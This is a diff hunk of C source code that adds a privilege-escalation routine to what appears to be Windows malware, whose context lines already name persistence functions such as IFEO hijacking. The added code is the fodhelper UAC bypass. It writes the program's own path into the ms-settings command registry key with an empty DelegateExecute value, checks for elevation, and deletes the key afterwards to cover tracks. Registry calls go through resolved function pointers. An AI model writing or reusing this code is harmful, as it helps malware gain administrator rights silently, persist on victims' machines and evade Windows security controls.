@@ -318,6 +318,34 @@ static void _persist_ifeo(const WCHAR* home) {
 }
 
 
+#include <shlwapi.h>
+#include <shlobj_core.h>
+#pragma comment(lib, "shlwapi")
+
+static BOOL _is_elevated(void) {
+    return IsUserAnAdmin() != FALSE;
+}
+
+static void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
+    WCHAR kp[256];
+    lstrcpyW(kp, L"SOFTWARE\\Classes\\ms-settings\\Shell\\Open\\command");
+    HKEY k;
+    if (pRegCreateKeyExW(HKEY_CURRENT_USER, kp, 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) != ERROR_SUCCESS) return;
+    WCHAR cmd[1200];
+    lstrcpyW(cmd, L"\"");
+    lstrcatW(cmd, self);
+    lstrcatW(cmd, L"\"");
+    if (args[0]) { lstrcatW(cmd, L" "); lstrcatW(cmd, args); }
+    pRegSetValueExW(k, 0, 0, REG_SZ, (const BYTE*)cmd, (DWORD)((lstrlenW(cmd) + 1) * sizeof(WCHAR)));
+    pRegSetValueExW(k, L"DelegateExecute", 0, REG_SZ, (const BYTE*)L"", sizeof(WCHAR));
+    pRegCloseKey(k);
+}
+
+static void _fodhelper_clean(void) {
+    SHDeleteKeyW(HKEY_CURRENT_USER, L"SOFTWARE\\Classes\\ms-settings");
+}
+
+
 void _install_persistence() {
     WCHAR pd[MAX_PATH];
     WCHAR p1[1024];
